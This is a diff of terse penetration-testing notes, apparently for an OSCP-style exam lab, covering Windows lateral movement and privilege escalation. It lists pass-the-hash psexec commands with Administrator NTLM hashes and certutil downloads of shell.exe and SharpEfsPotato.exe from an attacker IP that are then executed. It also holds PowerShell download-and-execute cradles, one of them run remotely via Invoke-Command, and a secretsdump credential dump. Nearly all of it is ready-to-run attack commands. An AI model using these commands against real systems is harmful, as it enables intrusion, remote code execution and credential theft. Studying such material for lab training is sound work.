@@ -14,13 +14,23 @@ MS01 nt authority psexec login
 impacket-psexec SRV22.oscp.exam/Administrator@192.168.123.206 -hashes aad3b435b51404eeaad3b435b51404ee:2a00a0a55d5a916e79c91ad30e770715
 ```
 
+powershell -ep bypass; cd C:\Windows\Tasks; certutil -urlcache -split -f http://192.168.49.123:8888/shell.exe shell.exe; certutil -urlcache -split -f http://192.168.49.123:8888/SharpEfsPotato.exe SharpEfsPotato.exe; ./SharpEfsPotato.exe -p shell.exe
+
 DC01 ADMIN HASH
 ```
 impacket-psexec DC20.OSCP.EXAM/Administrator@172.16.123.200 -hashes aad3b435b51404eeaad3b435b51404ee:696d727b83df00989facf251aa343f03
 ```
 
 ```
-powershell -ep bypass; cd C:\Windows\Tasks; certutil -urlcache -split -f http://192.168.49.123/shell.exe shell.exe; certutil -urlcache -split -f http://192.168.49.123/SharpEfsPotato.exe SharpEfsPotato.exe; ./SharpEfsPotato.exe -p shell.exe
+iex(new-object net.webclient).downloadstring('http://192.168.49.123:8888/PowerView.ps1')
+```
+
+```
+impacket-secretsdump --use-remoteSSMethod TOASTER@192.168.123.110
+```
+
+```
+Invoke-Command -ComputerName 192.168.123.111 -ScriptBlock {cmd /c "powershell -ep bypass iex (New-Object Net.WebClient).DownloadString('http://192.168.49.123:80/backup.ps1')"}
 ```
 
 ```
